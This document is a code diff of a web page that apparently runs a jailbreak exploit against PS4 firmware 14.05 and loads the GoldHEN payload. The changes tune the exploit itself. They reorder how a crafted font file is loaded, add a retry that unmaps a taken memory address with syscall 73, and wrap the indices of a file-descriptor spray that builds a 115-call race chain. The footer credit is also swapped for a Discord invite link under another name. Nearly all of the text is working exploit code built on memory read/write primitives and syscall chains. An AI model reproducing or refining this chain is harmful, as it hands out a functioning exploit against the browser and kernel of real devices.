@@ -31,7 +31,7 @@ body{font:13px/1.55 "Courier New",monospace;display:flex;flex-direction:column;o
 #bar i{display:block;height:100%;width:0;background:#ddd;transition:width .3s}
 #bar.bad i{background:#f66}
 #bar.ok i{background:#fff}
-#foot{padding:10px 18px;border-top:1px solid #292929;background:#000;flex:0 0 auto;color:#777;font-size:11px;letter-spacing:1px}
+#foot{padding:10px 18px;border-top:1px solid #292929;background:#000;flex:0 0 auto;color:#777;font-size:11px;letter-spacing:1px}#foot a{color:#9cf;text-decoration:underline}
 #b{display:block;width:100%;margin:12px 0 0;padding:16px 12px;background:#111;color:#fff;border:1px solid #555;border-radius:0;font:700 15px/1 "Courier New",monospace;letter-spacing:4px;cursor:pointer}
 #b:active{background:#fff;color:#000}
 #b.off,#b:disabled{opacity:.35;cursor:default}
@@ -49,7 +49,7 @@ body{font:13px/1.55 "Courier New",monospace;display:flex;flex-direction:column;o
 <div id="bar"><i id="fill"></i></div>
 <div id="log"></div>
 <button id="b" type="button">START</button>
-<div id="foot">© mansoor0x · fix by xiBryan</div>
+<div id="foot">© mansoor0x · fix by <a href="https://discord.gg/tXMZmU5NE2" target="_blank" rel="noopener">@Fatapotamis_</a></div>
 <!-- Hidden compatibility controls: retained for the original script. -->
 <select id="payload-select" disabled><option value="goldhen" selected>GoldHEN</option></select>
 <button id="btn-hen" type="button" disabled>GOLDHEN</button>
@@ -76,12 +76,9 @@ function run(){
     if(iw && iw.FontFace) installThen(iw.FontFace.prototype);
     plog("X1408S-IFRAME","iw="+(!!iw)+" idoc="+(!!idoc));
         var fontAb=null;
-    // PS4 WebKit (14.05) rejects responseType="arraybuffer" on a blocking request
-    // with InvalidAccessError. Read the font as binary text first (this works on
-    // 14.05), then try arraybuffer only if the text read gave no data.
-    try{ var fy=new XMLHttpRequest(); fy.open("GET","f.ttf",false); fy.overrideMimeType("text/plain; charset=x-user-defined"); fy.send(); var rt=fy.responseText; var fb=new Uint8Array(rt.length); for(var fi=0;fi<rt.length;fi++) fb[fi]=rt.charCodeAt(fi)&0xff; if(rt.length) fontAb=fb.buffer; }catch(e2){ plog("X1408S-FX2",String(e2)); }
+    try{ var fx=new XMLHttpRequest(); fx.open("GET","f.ttf",false); fx.responseType="arraybuffer"; fx.send(); if(fx.response) fontAb=fx.response; }catch(e){ plog("X1408S-FX1",String(e)); }
     if(!fontAb){
-      try{ var fx=new XMLHttpRequest(); fx.open("GET","f.ttf",false); fx.responseType="arraybuffer"; fx.send(); if(fx.response) fontAb=fx.response; }catch(e){ plog("X1408S-FX1",String(e)); }
+      try{ var fy=new XMLHttpRequest(); fy.open("GET","f.ttf",false); fy.overrideMimeType("text/plain; charset=x-user-defined"); fy.send(); var rt=fy.responseText; var fb=new Uint8Array(rt.length); for(var fi=0;fi<rt.length;fi++) fb[fi]=rt.charCodeAt(fi)&0xff; fontAb=fb.buffer; }catch(e2){ plog("X1408S-FX2",String(e2)); }
     }
     if(fontAb){ srcView=new Uint8Array(fontAb); plog("X1408S-FONT","len="+srcView.length); } else { plog("X1408S-FONT","FAIL"); }
     var fam2="Z"+Date.now(); var face2=new window.FontFace(fam2, srcView); document.fonts.add(face2); plog("X1408S-FACE2","fam2="+fam2);
@@ -927,10 +924,19 @@ function run(){
                   var highOk=true;
                   for(var mk=1; mk<=64; mk++){ if(mk===2 || mk===7 || mk===16) continue;
                     var ha=BigInt(mk)*0x100000000n;
-                    RW.write64(rig2.F,0n);
-                    wBuildCalls(rig2,[{num:477,args:[ha,0x4000n,7n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
-                    await rig2.rpc("fire",s2Lo,s2Hi);
-                    var hrv=RW.read64(rig2.F);
+                    var hrv=0n;
+                    for(var htry=0; htry<2; htry++){
+                      RW.write64(rig2.F,0n);
+                      wBuildCalls(rig2,[{num:477,args:[ha,0x4000n,7n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                      await rig2.rpc("fire",s2Lo,s2Hi);
+                      hrv=RW.read64(rig2.F);
+                      if(hrv===ha) break;
+                      // The hint address is taken, usually because an earlier run in this
+                      // browser session left a mapping there. Unmap it (syscall 73) and retry.
+                      RW.write64(rig2.F,0n);
+                      wBuildCalls(rig2,[{num:73,args:[ha,0x4000n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                      await rig2.rpc("fire",s2Lo,s2Hi);
+                    }
                     if(hrv!==ha){ highOk=false; highMap.push(mk+":BAD:0x"+hrv.toString(16)); }
                     else {
                       var hb=new Array(48).fill(0); put64b(hb,0x08,SAFE_OPS); put32b(hb,0x24,3); put32b(hb,0x28,1);
@@ -1076,13 +1082,17 @@ function run(){
                       if(fsfd>=127n) break;
                     }
                     if(fillAbort || sprayCalls.length<48){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
+                    plog("X1408S-FILL","add="+fillAdd+" n="+sprayCalls.length+" last=0x"+fillLast.toString(16));
                     var delayC=0;
+                    // Some consoles (PS4 Pro) already hold more fds, so fewer spray calls are
+                    // built. Wrap the index to keep the 115-call chain the race needs.
+                    var scN=sprayCalls.length;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
-                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm]);
+                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm % scN]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw]);
+                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw % scN]);
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
